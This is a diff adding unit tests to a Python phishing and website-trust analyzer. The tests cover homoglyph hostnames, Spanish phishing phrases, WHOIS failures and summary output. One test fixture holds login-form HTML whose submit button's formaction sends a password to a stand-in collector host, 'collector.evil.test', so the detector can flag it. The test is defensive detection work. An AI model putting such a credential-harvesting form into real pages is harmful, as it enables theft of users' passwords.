@@ -1710,3 +1710,47 @@ class AccuracyAndSpeedTests(unittest.TestCase):
     def test_unicode_hostname_counts_as_idn(self):
         rep, _ = self._reputation("https://p\u0430ypal.com")
         self.assertTrue(rep["punycode"])
+
+    def test_submit_button_formaction_is_checked(self):
+        analyzer = WebsiteTrustAnalyzer("example.com")
+        analyzer._fetch_url = lambda: SimpleNamespace(
+            url="https://example.com/login",
+            text="<form action='/session'><input type='password'>"
+            "<button formaction='https://collector.evil.test/'>Entrar</button></form>",
+        )
+        analyzer._check_content_analysis()
+        self.assertIn("collector.evil.test", analyzer.results["content"]["credential_form_risks"][0])
+
+    def test_actualice_sus_datos_is_detected(self):
+        analyzer = WebsiteTrustAnalyzer("example.com")
+        analyzer._fetch_url = lambda: SimpleNamespace(text="<p>Actualice sus datos bancarios</p>")
+        analyzer._check_content_analysis()
+        self.assertEqual(len(analyzer.results["content"]["suspicious_patterns"]), 1)
+
+    def test_whois_and_rdap_failure_is_unknown_age_not_zero(self):
+        analyzer = WebsiteTrustAnalyzer("example.com")
+
+        def broken_whois(_d):
+            raise ConnectionError("port 43 blocked")
+
+        with (
+            patch("urlv.web.site.whois.whois", broken_whois),
+            patch.object(analyzer, "_rdap_creation_date", return_value=None),
+        ):
+            analyzer._check_domain_info()
+
+        self.assertEqual(analyzer.results["domain"]["age_status"], "unknown")
+        self.assertEqual(analyzer.max_score, 0)
+
+    def test_summary_shows_new_reputation_and_credential_signals(self):
+        from urlv import render
+
+        results = {
+            "reputation": {"length": 20, "subdomain_count": 1, "brand_impersonation": ["paypal"]},
+            "content": {"content_length": 10, "credential_form_risks": ["Formulario de contraseña envía a otro dominio (x.test)"]},
+        }
+        with render.console.capture() as cap:
+            render.print_rich_summary("evil.com", "https://evil.com", results)
+        out = cap.get()
+        self.assertIn("paypal", out)
+        self.assertIn("Peligro", out)
